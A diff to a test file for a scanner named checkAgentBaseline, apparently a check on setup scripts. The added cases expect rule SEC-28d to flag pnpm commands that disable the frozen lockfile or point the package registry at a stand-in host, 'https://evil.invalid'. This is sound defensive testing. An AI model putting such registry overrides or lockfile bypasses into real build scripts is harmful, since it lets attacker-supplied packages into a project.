@@ -346,6 +346,7 @@ describe("checkAgentBaseline", () => {
   it("fails a frozen lockfile switched off by a variable", () => {
     expect(cites(run("PNPM_FROZEN_LOCKFILE=false pnpm install --frozen-lockfile"))).toEqual(["SEC-28d"]);
     expect(run("#!/bin/sh", "export npm_config_frozen_lockfile=0").findings.map((finding) => finding.where)).toEqual(["scripts/setup.sh:2"]);
+    expect(cites(run("pnpm_config_frozen_lockfile=false pnpm install --frozen-lockfile"))).toEqual(["SEC-28d"]);
   });
 
   it("tells a global install what a lockfile install cannot", () => {
@@ -376,6 +377,8 @@ describe("checkAgentBaseline", () => {
   it("fails npm's registry set by a variable, on the run line and exported", () => {
     expect(cites(run("npm_config_registry=https://evil.invalid npm ci"))).toEqual(["SEC-28d"]);
     expect(cites(run("env NPM_CONFIG_REGISTRY=https://evil.invalid npm ci"))).toEqual(["SEC-28d"]);
+    expect(cites(run("pnpm_config_registry=https://evil.invalid pnpm install --frozen-lockfile"))).toEqual(["SEC-28d"]);
+    expect(cites(run("export PNPM_CONFIG_REGISTRY=https://evil.invalid"))).toEqual(["SEC-28d"]);
     const verdict = run("#!/bin/sh", "export npm_config_registry=https://evil.invalid");
     expect(cites(verdict)).toEqual(["SEC-28d"]);
     expect(verdict.findings[0]?.where).toBe("scripts/setup.sh:2");
